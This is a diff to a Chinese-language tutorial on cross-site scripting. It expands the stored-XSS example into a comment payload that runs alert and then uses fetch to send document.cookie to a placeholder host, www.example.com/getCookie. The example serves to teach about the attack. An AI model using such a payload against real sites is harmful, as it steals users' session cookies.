@@ -33,7 +33,15 @@ Cross-Site Scripting（跨站脚本攻击）简称 XSS，是一种代码注入�
 
 ### 例子
 
-服务端没过滤 <script> 等相关字符，导致服务端如果渲染这部分数据的话，会产生影响。例如评论输入 <script>alert('hi')</script>
+服务端没过滤 <script> 等相关字符，导致服务端如果渲染这部分数据的话，会产生影响。
+
+例如评论输入:
+
+```
+<script>alert('hi'); fetch(`www.example.com/getCookie?cookie=${document.cookie}`)</script>
+```
+
+之后存入数据库，服务端输出这部分数据到页面
 
 ## 反射型 XSS
 
